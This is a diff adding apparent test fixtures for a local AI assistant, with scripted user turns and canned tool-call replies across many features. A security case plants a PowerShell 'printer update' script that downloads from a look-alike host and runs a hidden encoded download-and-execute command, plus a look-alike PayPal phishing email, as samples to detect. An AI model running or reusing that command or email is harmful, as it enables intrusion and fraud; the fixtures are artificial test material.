+              "id": "call_song",
+              "name": "make_music",
+              "arguments": {
+                "prompt": "lo-fi, calm, piano, rain sounds, 80 bpm",
+                "seconds": 20,
+                "title": "Rain on the Window"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Here is Rain on the Window, a calm lo-fi piece."
+        }
+      ]
+    },
+    "make-image-shelf": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "painter": {
+          "engine": "sdcpp",
+          "sdcpp": {
+            "exe": "<NODE>",
+            "preArgs": [
+              "<FAKE>/fake-sd.mjs"
+            ],
+            "timeoutSeconds": 300,
+            "videoFormat": "webm",
+            "image": {
+              "diffusionModel": "<HOME>/home/painter-models/z-image.gguf",
+              "vae": "<HOME>/home/painter-models/ae.safetensors",
+              "steps": 8
+            },
+            "video": null,
+            "edit": null
+          }
+        }
+      },
+      "files": {
+        "inn/references/refs.json": [
+          {
+            "id": "a1b2c3d4",
+            "name": "Chat picture 2026-03-14 06:20",
+            "kind": "chat",
+            "notes": "",
+            "file": "a1b2c3d4.png",
+            "added": "2026-03-14",
+            "width": 1,
+            "height": 1,
+            "turn": 1
+          },
+          {
+            "id": "e5f6a7b8",
+            "name": "Mia",
+            "kind": "character",
+            "notes": "red scarf, always smiling",
+            "file": "e5f6a7b8.jpg",
+            "added": "2026-03-10",
+            "width": 1,
+            "height": 1,
+            "turn": 1,
+            "seen": "A girl with short black hair and a red scarf, drawn in a soft watercolour style."
+          }
+        ],
+        "painter-models/z-image.gguf": "GGUF",
+        "painter-models/ae.safetensors": "VAE"
+      },
+      "pictures": {
+        "inn/references/a1b2c3d4.png": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==",
+        "inn/references/e5f6a7b8.jpg": "/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkSEw8UHRofHh0aHBwgJC4nICIsIxwcKDcpLDAxNDQ0Hyc5PTgyPC4zNDL/wAALCAABAAEBAREA/8QAFAABAAAAAAAAAAAAAAAAAAAACf/EABQQAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQEAAD8AKp//2Q=="
+      },
+      "turns": [
+        {
+          "text": "Paint Mia walking on a beach",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_paint",
+              "name": "make_image",
+              "arguments": {
+                "prompt": "Mia walking on a sandy beach at sunset",
+                "reference": [
+                  "Mia"
+                ],
+                "mode": "start_from"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Here is Mia on the beach."
+        }
+      ]
+    },
+    "make-image-attached": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "painter": {
+          "engine": "sdcpp",
+          "sdcpp": {
+            "exe": "<NODE>",
+            "preArgs": [
+              "<FAKE>/fake-sd.mjs"
+            ],
+            "timeoutSeconds": 300,
+            "videoFormat": "webm",
+            "image": {
+              "diffusionModel": "<HOME>/home/painter-models/z-image.gguf",
+              "vae": "<HOME>/home/painter-models/ae.safetensors",
+              "steps": 8
+            },
+            "video": null,
+            "edit": null
+          }
+        }
+      },
+      "vision": [
+        "qwen3.6:27b"
+      ],
+      "hardware": {
+        "freeGB": 500
+      },
+      "files": {
+        "inn/references/refs.json": [
+          {
+            "id": "a1b2c3d4",
+            "name": "Chat picture 2026-03-14 06:20",
+            "kind": "chat",
+            "notes": "",
+            "file": "a1b2c3d4.png",
+            "added": "2026-03-14",
+            "width": 1,
+            "height": 1,
+            "turn": 1
+          },
+          {
+            "id": "e5f6a7b8",
+            "name": "Mia",
+            "kind": "character",
+            "notes": "red scarf, always smiling",
+            "file": "e5f6a7b8.jpg",
+            "added": "2026-03-10",
+            "width": 1,
+            "height": 1,
+            "turn": 1,
+            "seen": "A girl with short black hair and a red scarf, drawn in a soft watercolour style."
+          }
+        ],
+        "painter-models/z-image.gguf": "GGUF",
+        "painter-models/ae.safetensors": "VAE"
+      },
+      "pictures": {
+        "inn/references/a1b2c3d4.png": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==",
+        "inn/references/e5f6a7b8.jpg": "/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkSEw8UHRofHh0aHBwgJC4nICIsIxwcKDcpLDAxNDQ0Hyc5PTgyPC4zNDL/wAALCAABAAEBAREA/8QAFAABAAAAAAAAAAAAAAAAAAAACf/EABQQAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQEAAD8AKp//2Q=="
+      },
+      "turns": [
+        {
+          "text": "Make this picture brighter",
+          "effort": "low",
+          "refs": [
+            "a1b2c3d4"
+          ]
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_paint",
+              "name": "make_image",
+              "arguments": {
+                "prompt": "make it brighter"
+              }
+            }
+          ]
+        },
+        {
+          "content": "I need a picture editor for that."
+        }
+      ]
+    },
+    "routines-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "routines": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "inn/bob/routines/r1.json": {
+          "bobRoutine": 1,
+          "id": "r1",
+          "name": "Plant reminder",
+          "what": "",
+          "nodes": [
+            {
+              "id": "n1",
+              "kind": "trigger.manual",
+              "x": 80,
+              "y": 120,
+              "f": {}
+            },
+            {
+              "id": "n2",
+              "kind": "out.notice",
+              "x": 300,
+              "y": 120,
+              "f": {
+                "text": "Water the plants"
+              }
+            }
+          ],
+          "wires": [
+            {
+              "from": "n1",
+              "out": "then",
+              "to": "n2"
+            }
+          ]
+        },
+        "inn/bob/routines/state.json": {
+          "r1": {
+            "approved": {
+              "hash": "1117edfa8d",
+              "at": 1781524800000,
+              "lines": [
+                "Starts: when you press Run now",
+                "Adds to your notice board"
+              ]
+            },
+            "on": true,
+            "fails": 0,
+            "onAt": 1781524800000
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "List my routines, then run the plant one now.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "routines",
+              "arguments": {
+                "action": "list"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "routines",
+              "arguments": {
+                "action": "run",
+                "id": "r1"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "routines",
+              "arguments": {
+                "action": "run",
+                "id": "nope"
+              }
+            }
+          ]
+        },
+        {
+          "content": "It ran and put Water the plants on your notice board."
+        }
+      ]
+    },
+    "maker-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "maker": {
+            "on": true
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "Make yourself a tool that counts words, then count the words in 'the quick brown fox', then list your tools.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "make_tool",
+              "arguments": {
+                "name": "bad_one",
+                "what": "Counts the words in a piece of text.",
+                "when": "Sam wants a word count of some text",
+                "inputs": {
+                  "text": {
+                    "type": "string",
+                    "description": "The text to count"
+                  }
+                },
+                "code": "import { execSync } from 'node:child_process';\nexport async function run(input) {\n  return execSync('echo hi').toString();\n}\n",
+                "test": {
+                  "text": "one two three"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "make_tool",
+              "arguments": {
+                "name": "word_count",
+                "what": "Counts the words in a piece of text.",
+                "when": "Sam wants a word count of some text",
+                "inputs": {
+                  "text": {
+                    "type": "string",
+                    "description": "The text to count"
+                  }
+                },
+                "code": "export async function run(input) {\n  const n = String(input.text || '').trim().split(/\\s+/).filter(Boolean).length;\n  return `${n} words`;\n}\n",
+                "test": {
+                  "text": "one two three"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "content": "PASS\nIt counts words and does nothing else."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "use_my_tool",
+              "arguments": {
+                "name": "word_count",
+                "input": {
+                  "text": "the quick brown fox"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "my_tools",
+              "arguments": {
+                "action": "list"
+              }
+            }
+          ]
+        },
+        {
+          "content": "I made word_count; it says 4 words."
+        }
+      ]
+    },
+    "packs-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "packs": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "inn/tool-packs/word-tools/bob-pack.json": "{\n  \"bobPack\": 1,\n  \"id\": \"word-tools\",\n  \"name\": \"Word tools\",\n  \"what\": \"Small tools for counting and tidying words.\",\n  \"by\": \"Example Maker\",\n  \"version\": \"1.0.0\",\n  \"tools\": [\n    {\n      \"name\": \"word_count\",\n      \"what\": \"Counts the words in a text.\",\n      \"file\": \"tools/word_count.mjs\",\n      \"inputs\": {\n        \"text\": {\n          \"type\": \"string\",\n          \"description\": \"The text to count\"\n        }\n      }\n    }\n  ],\n  \"jobs\": [\n    {\n      \"name\": \"Tidy a note\",\n      \"when\": \"a note is messy\",\n      \"steps\": [\n        \"Read the note.\",\n        \"Fix its spelling and keep its meaning.\",\n        \"Save it beside the old one.\"\n      ]\n    }\n  ]\n}",
+        "inn/tool-packs/word-tools/tools/word_count.mjs": "export async function run(input) {\n  const n = String(input.text || '').trim().split(/\\s+/).filter(Boolean).length;\n  return `${n} words`;\n}\n",
+        "inn/bob/tool-packs.json": {
+          "word-tools": {
+            "on": true,
+            "name": "Word tools",
+            "what": "Small tools for counting and tidying words.",
+            "by": "Example Maker",
+            "version": "1.0.0",
+            "link": "",
+            "tools": [
+              {
+                "name": "word_count",
+                "what": "Counts the words in a text.",
+                "file": "tools/word_count.mjs",
+                "inputs": {
+                  "text": {
+                    "type": "string",
+                    "description": "The text to count"
+                  }
+                },
+                "files": "none",
+                "internet": false,
+                "timeoutSec": 30
+              }
+            ],
+            "jobs": [
+              {
+                "name": "Tidy a note",
+                "when": "a note is messy",
+                "steps": [
+                  "Read the note.",
+                  "Fix its spelling and keep its meaning.",
+                  "Save it beside the old one."
+                ]
+              }
+            ],
+            "hashes": {
+              "bob-pack.json": "6e03e5e13fdf050f9d7d99a25b516e4a5a0ac5c116698f4b77005ed22e1157eb",
+              "tools/word_count.mjs": "cc65532abf87fddea9c9057f0a3b3765922c3332c672c0742a6cbe0cc55c6fe2"
+            },
+            "bytes": 807,
+            "at": 1781524800000,
+            "lastUsed": 0
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "See what my tool packs have, count the words in 'the quick brown fox' with the word tools pack, then get the steps of its tidy job.",
+          "effort": "low",
+          "approve": true,
+          "look": [
+            "inn/bob/tool-packs.json"
+          ]
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "pack_tools",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "use_pack_tool",
+              "arguments": {
+                "pack": "word-tools",
+                "tool": "word_count",
+                "inputs": {
+                  "text": "the quick brown fox"
+                },
+                "why": "Sam asked for a word count"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "pack_job",
+              "arguments": {
+                "pack": "Word tools",
+                "job": "tidy"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "use_pack_tool",
+              "arguments": {
+                "pack": "word-tools",
+                "tool": "nope",
+                "inputs": {}
+              }
+            }
+          ]
+        },
+        {
+          "content": "The word tools pack counted 4 words, and its tidy job has three steps."
+        }
+      ]
+    },
+    "schedules-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "schedules": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "inn/bob/schedules.json": "{\n  \"version\": 1,\n  \"schedules\": [\n    {\n      \"id\": \"a1b2c3d4\",\n      \"name\": \"Back up notes\",\n      \"job\": {\n        \"kind\": \"chat\",\n        \"task\": \"Copy my notes folder to the backup drive.\"\n      },\n      \"when\": {\n        \"type\": \"daily\",\n        \"at\": \"18:00\"\n      },\n      \"enabled\": true,\n      \"createdAt\": \"2026-03-01T10:00:00.000Z\",\n      \"enabledAt\": \"2026-03-01T10:00:00.000Z\",\n      \"lastRun\": \"2026-03-13T18:00:00.000Z\",\n      \"lastResult\": {\n        \"ok\": true,\n        \"note\": \"started in the Schedules chat (1234abcd)\",\n        \"at\": \"2026-03-13T18:00:00.000Z\"\n      },\n      \"runs\": 12\n    }\n  ]\n}"
+      },
+      "turns": [
+        {
+          "text": "List my schedules, switch off the backup one, then add one: every weekday at 08:00 check my Downloads for new files.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "list_schedules",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "change_schedule",
+              "arguments": {
+                "id": "a1b2c3d4",
+                "action": "off"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "schedule_job",
+              "arguments": {
+                "name": "Check Downloads",
+                "task": "Check my Downloads folder for new files and tell me what is new.",
+                "type": "weekly",
+                "at": "08:00",
+                "days": [
+                  "mon",
+                  "tue",
+                  "wed",
+                  "thu",
+                  "fri"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "content": "Done: the backup schedule is off, and Check Downloads runs every weekday at 08:00."
+        }
+      ]
+    },
+    "mcp-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "mcp": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "inn/bob/mcp-servers.json": {
+          "servers": [
+            {
+              "id": "fake-studio",
+              "name": "Fake Studio",
+              "cmd": "node",
+              "args": [
+                "<HOME>/home/apps/fake-mcp.mjs"
+              ],
+              "cwd": "<HOME>/home/apps",
+              "on": true
+            }
+          ]
+        },
+        "apps/fake-mcp.mjs": "// A tiny MCP server for the mcp-hand case: one JSON-RPC message per line on stdin and stdout.\nimport readline from 'node:readline';\nconst tools = [\n  { name: 'add_cube', description: 'Add a cube to the scene. It is placed at the centre.', inputSchema: { type: 'object', properties: { name: { type: 'string', description: 'What to call it.' }, size: { type: 'number' } }, required: ['name'] } },\n  { name: 'list_objects', description: 'List the objects in the scene.', inputSchema: { type: 'object', properties: {} }, annotations: { readOnlyHint: true } }\n];\nconst scene = ['Camera', 'Light'];\nconst send = (m) => process.stdout.write(JSON.stringify(m) + '\\n');\nreadline.createInterface({ input: process.stdin }).on('line', (line) => {\n  let m;\n  try { m = JSON.parse(line); } catch { return; }\n  if (m.id === undefined) return;\n  if (m.method === 'initialize') send({ jsonrpc: '2.0', id: m.id, result: { protocolVersion: '2025-06-18', capabilities: { tools: {} }, serverInfo: { name: 'fake-studio', version: '1.0.0' } } });\n  else if (m.method === 'tools/list') send({ jsonrpc: '2.0', id: m.id, result: { tools } });\n  else if (m.method === 'tools/call' && m.params.name === 'add_cube') { scene.push(m.params.arguments.name); send({ jsonrpc: '2.0', id: m.id, result: { content: [{ type: 'text', text: `Added the cube ${m.params.arguments.name} (size ${m.params.arguments.size ?? 1}).` }] } }); }\n  else if (m.method === 'tools/call' && m.params.name === 'list_objects') send({ jsonrpc: '2.0', id: m.id, result: { content: [{ type: 'text', text: scene.join(', ') }] } });\n  else send({ jsonrpc: '2.0', id: m.id, error: { code: -32601, message: 'Unknown method.' } });\n});\n"
+      },
+      "turns": [
+        {
+          "text": "In Fake Studio, add a cube called Box of size 2.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "mcp_tools",
+              "arguments": {
+                "app": "Fake Studio"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "mcp_use",
+              "arguments": {
+                "app": "Fake Studio",
+                "tool": "add_cube",
+                "inputs": {
+                  "name": "Box",
+                  "size": 2
+                },
+                "why": "the cube Sam asked for"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Added the cube Box (size 2) in Fake Studio."
+        }
+      ]
+    },
+    "security-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/bob/settings.json": {
+          "hands": {
+            "enabled": true,
+            "security": {
+              "on": true
+            },
+            "folders": [
+              "<HOME>/home/Docs"
+            ]
+          }
+        },
+        "Docs/printer-update.ps1": "# Printer driver update helper\n$log = \"$env:TEMP\\update.log\"\nInvoke-WebRequest -Uri 'https://cdn-update.files-cloud.top/driver.zip' -OutFile \"$env:TEMP\\driver.zip\"\npowershell.exe -NoP -W Hidden -ExecutionPolicy Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHUAcABkAGEAdABlAC4AZgBpAGwAZQBzAC0AYwBsAG8AdQBkAC4AdABvAHAALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=\n",
+        "Docs/account-notice.eml": "Return-Path: <bounce@mailer.bulk-send.net>\nReceived: from mx1.bulk-send.net (mx1.bulk-send.net [203.0.113.7])\n\tby mx.example.org; Thu, 12 Mar 2026 08:14:02 +0000\nReceived: from relay.bulk-send.net by mx1.bulk-send.net; Thu, 12 Mar 2026 08:13:58 +0000\nAuthentication-Results: mx.example.org; spf=fail smtp.mailfrom=bulk-send.net; dkim=none; dmarc=fail header.from=paypa1-secure.com\nFrom: \"PayPal Support\" <service@paypa1-secure.com>\nReply-To: <help-desk@quick-refunds.top>\nTo: <sam@example.org>\nSubject: Your account will be suspended within 24 hours\nDate: Thu, 12 Mar 2026 08:13:55 +0000\nMIME-Version: 1.0\nContent-Type: text/html; charset=utf-8\n\n<p>Dear customer,</p>\n<p>We noticed unusual sign-in activity. Verify your account immediately or it will be suspended.</p>\n<p><a href=\"https://paypa1-login.top/verify?id=8812\">www.paypal.com/verify</a></p>\n<p>PayPal Security Team</p>\n",
+        "Docs/beach.jpg": {
+          "base64": "/9j/4AAQSkZJRgABAQAAAQABAAD/4QC2RXhpZgAATU0AKgAAAAgAAwEPAAIAAAALAAAAMgEQAAIAAAAJAAAAPoglAAQAAAABAAAASAAAAABQaXhlbCBMYWJzAABQTC03IFBybwAAAAQAAQACAAAAAk4AAAAAAgAFAAAAAwAAAH4AAwACAAAAAlcAAAAABAAFAAAAAwAAAJYAAAAAAAAAMwAAAAEAAAAeAAAAAQAAAAwAAAABAAAAAAAAAAEAAAAHAAAAAQAAACcAAAAB/9sAQwAQCwwODAoQDg0OEhEQExgoGhgWFhgxIyUdKDozPTw5Mzg3QEhcTkBEV0U3OFBtUVdfYmdoZz5NcXlwZHhcZWdj/9sAQwEREhIYFRgvGhovY0I4QmNjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2NjY2Nj/8AAEQgACAAIAwEiAAIRAQMRAf/EAB8AAAEFAQEBAQEBAAAAAAAAAAABAgMEBQYHCAkKC//EALUQAAIBAwMCBAMFBQQEAAABfQECAwAEEQUSITFBBhNRYQcicRQygZGhCCNCscEVUtHwJDNicoIJChYXGBkaJSYnKCkqNDU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVmZ2hpanN0dXZ3eHl6g4SFhoeIiYqSk5SVlpeYmZqio6Slpqeoqaqys7S1tre4ubrCw8TFxsfIycrS09TV1tfY2drh4uPk5ebn6Onq8fLz9PX29/j5+v/EAB8BAAMBAQEBAQEBAQEAAAAAAAABAgMEBQYHCAkKC//EALURAAIBAgQEAwQHBQQEAAECdwABAgMRBAUhMQYSQVEHYXETIjKBCBRCkaGxwQkjM1LwFWJy0QoWJDThJfEXGBkaJicoKSo1Njc4OTpDREVGR0hJSlNUVVZXWFlaY2RlZmdoaWpzdHV2d3h5eoKDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uLj5OXm5+jp6vLz9PX29/j5+v/aAAwDAQACEQMRAD8Akooorxj1j//Z"
+        }
+      },
+      "turns": [
+        {
+          "text": "Is this script in Docs safe, and is the account notice email real? Then make a clean copy of beach.jpg without the GPS, and tell me how to spot phishing.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "inspect_file",
+              "arguments": {
+                "path": "<HOME>/home/Docs/printer-update.ps1"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "inspect_file",
+              "arguments": {
+                "path": "<HOME>/home/Docs/account-notice.eml"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "strip_metadata",
+              "arguments": {
+                "paths": [
+                  "<HOME>/home/Docs/beach.jpg"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "security_tips",
+              "arguments": {
+                "topic": "phishing"
+              }
+            }
+          ]
+        },
+        {
+          "content": "The script is dangerous: it hides a download-and-run command. The email is a fake from a look-alike address. The clean copy is beach-clean.jpg, without the GPS or camera details."
+        }
+      ]
+    },
+    "apps-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "apps": {
+            "on": true
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "Open a terminal app for me.",
+          "effort": "low",
+          "approve": false
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "open_app",
+              "arguments": {
+                "name": "Terminal"
+              }
+            }
+          ]
+        },
+        {
+          "content": "I can't open Terminal: terminals are off limits to the Apps hand. Commands go through the Run Hand instead."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "app_look",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "content": "All right, I won't look at your windows."
+        }
+      ]
+    },
+    "browser-hand": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "browser": {
+            "on": true
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "Open example.com in your browser and tell me what the page says.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "browser_read",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "content": "I couldn't use the browser here, so I can't say what example.com shows. I can read it as text with fetch_page if you like."
+        }
+      ]
+    },
+    "reminders-repeat": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "moreTools": {
+          "repeatReminders": true
+        }
+      },
+      "files": {
+        "inn/bob/reminders.json": [
+          {
+            "id": "k3x9p2",
+            "at": 1773590400000,
+            "local": "2026-03-15T16:00",
+            "text": "Pick up the parcel"
+          }
+        ]
+      },
+      "turns": [
+        {
+          "text": "Remind me to stretch at 6 pm every weekday, to pay the rent at 8 on the last day of each month, and to call Mum this Sunday at 5.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "reminders",
+              "arguments": {
+                "action": "add",
+                "time": "2026-03-14T18:00",
+                "text": "Stretch",
+                "every": "weekday"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "reminders",
+              "arguments": {
+                "action": "add",
+                "time": "2026-03-31T08:00",
+                "text": "Pay the rent",
+                "every": "month",
+                "urgent": true
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "reminders",
+              "arguments": {
+                "action": "add",
+                "time": "2026-03-15T17:00",
+                "text": "Call Mum",
+                "every": "fortnightly"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "reminders",
+              "arguments": {
+                "action": "list"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Set: stretching every weekday at 18:00 from Monday, the rent on the 31st at 08:00 each month, and Mum this Sunday at 17:00."
+        }
+      ]
+    },
+    "remember-forget": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "moreTools": {
+          "forgetMemory": true
+        }
+      },
+      "files": {
+        "inn/bob-memory.md": "# Memory\n- Sam likes green tea (2026-03-01)\n- The boiler service is due in March (2026-03-02)\n- The boiler is a Worcester combi (2026-03-03)\n- Sam’s budget is 400 a month (2026-03-04)\n"
+      },
+      "turns": [
+        {
+          "text": "Forget that I like green tea, the boiler note, my cat and my budget.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "remember",
+              "arguments": {
+                "action": "forget",
+                "fact": "Sam likes green tea"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "remember",
+              "arguments": {
+                "action": "forget",
+                "fact": "boiler"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "remember",
+              "arguments": {
+                "action": "forget",
+                "fact": "my cat"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "remember",
+              "arguments": {
+                "fact": "Sam's budget is 400 a month",
+                "replaces": "- Sam's budget is 400 a month"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_e",
+              "name": "remember",
+              "arguments": {
+                "action": "forget",
+                "fact": "\"my budget\""
+              }
+            }
+          ]
+        },
+        {
+          "content": "Green tea and the budget are forgotten. Two lines mention the boiler, so tell me which one. I had nothing about a cat."
+        }
+      ]
+    },
+    "remember-forget-off": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/bob-memory.md": "# Memory\n- Sam likes green tea (2026-03-01)\n"
+      },
+      "turns": [
+        {
+          "text": "Forget that I like green tea.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "remember",
+              "arguments": {
+                "action": "forget",
+                "fact": "Sam likes green tea"
+              }
+            }
+          ]
+        },
+        {
+          "content": "I can't forget single memories while that switch is off, so nothing was removed."
+        }
+      ]
+    },
+    "list-folder-sort": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/garden/beds/north.txt": "kale\n",
+        "inn/garden/seeds.txt": "tomato\nbean\n",
+        "inn/garden/Plan-2.md": "# Plan\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater every morning.\nWater 